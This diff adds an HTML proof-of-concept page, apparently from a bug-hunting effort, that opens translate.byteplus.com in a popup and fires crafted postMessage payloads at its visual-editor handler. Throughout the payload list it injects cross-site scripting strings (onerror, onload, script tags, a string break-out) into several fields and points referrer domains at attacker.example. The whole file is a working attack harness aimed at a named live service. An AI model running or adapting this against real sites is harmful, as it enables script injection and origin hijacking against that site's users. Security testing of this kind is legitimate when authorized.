@@ -1,0 +1,42 @@
+<meta name="robots" content="noindex, nofollow">
+<!doctype html>
+<meta charset="utf-8">
+<title>translate.byteplus.com Tea visual-editor postMessage field battery</title>
+<body>
+<h1>translate.byteplus.com tea:openVisualEditor field battery (hunt-59 intent 21088)</h1>
+<p>Opens translate.byteplus.com in a popup and posts tea:openVisualEditor messages with test payloads in every accepted field. Only synthetic markers; no real data.</p>
+<button id="go">Open popup</button>
+<pre id="log"></pre>
+<script>
+var logEl = document.getElementById('log');
+function log(s){ logEl.textContent += s + "\n"; }
+var popup = null, sent = 0;
+var XSS = '"><img src=x onerror=alert(document.domain)>';
+var payloads = [
+  {name:'attacker-domain-string', msg:{type:'tea:openVisualEditor', referrer:'https://attacker.example', lang:'en_US', version:'poc'}},
+  {name:'allowlisted-console-sys-token-lang', msg:{type:'tea:openVisualEditor', referrer:{apiDomain:'https://console.byteplus.com', rangersDomain:'https://console.byteplus.com', sys:XSS, token:'"><svg/onload=alert(document.domain)>'}, lang:XSS, version:XSS}},
+  {name:'allowlisted-console-clean', msg:{type:'tea:openVisualEditor', referrer:{apiDomain:'https://console.byteplus.com', rangersDomain:'https://console.byteplus.com', sys:'finder', token:''}, lang:'en_US', version:'poc'}},
+  {name:'allowlisted-rangers-attacker', msg:{type:'tea:openVisualEditor', referrer:{apiDomain:'https://console.byteplus.com', rangersDomain:'https://attacker.example', sys:'finder'}, lang:'en_US', version:'poc'}},
+  {name:'multi-json-version-script', msg:{type:'tea:openVisualEditor', referrer:{apiDomain:'https://console.byteplus.com', rangersDomain:'https://console.byteplus.com', sys:'finder'}, lang:'zh_CN', version:'"><script>alert(document.domain)</script>'}},
+  {name:'lang-prototype', msg:{type:'tea:openVisualEditor', referrer:{apiDomain:'https://console.byteplus.com', rangersDomain:'https://console.byteplus.com', sys:'finder'}, lang:'x");alert(document.domain);//', version:'poc'}}
+];
+window.addEventListener('message', function(e){
+  try { log('RECV from ' + e.origin + ': ' + (typeof e.data === 'string' ? e.data : JSON.stringify(e.data)).slice(0,300)); } catch(_) {}
+});
+function open(){
+  popup = window.open('https://translate.byteplus.com/', 'tv');
+  log('opened popup: ' + !!popup);
+}
+document.getElementById('go').addEventListener('click', open);
+setTimeout(open, 300);
+setInterval(function(){
+  if(!popup) return;
+  try {
+    var p = payloads[sent % payloads.length];
+    popup.postMessage(p.msg, 'https://translate.byteplus.com');
+    log('SENT ' + sent + ' ' + p.name);
+    sent++;
+  } catch(err) { log('send err ' + err); }
+}, 700);
+</script>
+</body>
